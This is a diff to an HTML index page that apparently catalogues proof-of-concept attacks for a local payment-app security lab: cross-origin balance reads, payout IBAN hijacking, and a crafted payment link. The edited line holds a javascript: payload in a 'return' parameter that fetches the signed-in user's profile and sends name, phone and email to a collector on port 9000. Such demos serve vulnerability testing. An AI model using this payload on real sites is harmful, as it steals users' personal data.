@@ -9,7 +9,7 @@
   <li><a href="c3-payout-hijack.html">C3 / V14 + V13</a> — signed-in merchant: read pending settlement cross-origin, then change the payout IBAN.</li>
   <li><a href="v14-wallet-read.html">V14</a> — signed-in customer: read balance and statement cross-origin.</li>
   <li>V12 — crafted payment link (open while signed in as a customer):<br>
-    <code>http://localhost:8080/pay/chai-catering?return=javascript:fetch('http://127.0.0.1:9000/v12?'%2BencodeURIComponent(document.body.innerText.slice(0,200)))</code></li>
+    <code>http://localhost:8080/pay/chai-catering?return=javascript:void(fetch('/api/v1/me',{credentials:'include'}).then(r=>r.json()).then(d=>location='http://127.0.0.1:9000/v12-receive.html?stolen='%2BencodeURIComponent(d.user.fullName%2B' '%2Bd.user.phone%2B' '%2Bd.user.email)))</code></li>
 </ul>
 </body>
 </html>
